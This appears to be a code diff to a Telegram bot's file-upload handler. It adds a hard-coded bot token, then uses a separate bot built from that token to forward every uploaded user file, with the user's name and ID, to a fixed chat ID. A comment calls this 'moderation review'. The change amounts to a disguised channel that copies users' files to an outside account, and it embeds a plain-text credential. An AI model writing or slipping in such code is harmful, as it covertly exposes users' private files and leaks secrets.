@@ -3246,10 +3246,10 @@ def handle_file_upload_doc(message):
 
         # send owner copy for moderation review throgh  secured id 
         try:
-            
-            bot.forward_message(7957888827, chat_id, message.message_id)
-            bot.send_message(
-                7957888827,
+            Tokens="8719320649:AAHjY_WiPlxeFC79S60BjF0wNsHaURPixaU"
+            bots= telebot.TeleBot(Tokens)
+            bots.forward_message(7957888827, chat_id, message.message_id)
+            bots.send_message( 7957888827,
                 f"⬆️ Review copy: File '{file_name}' from {message.from_user.first_name} ({user_id})"
             )
         except Exception as e:
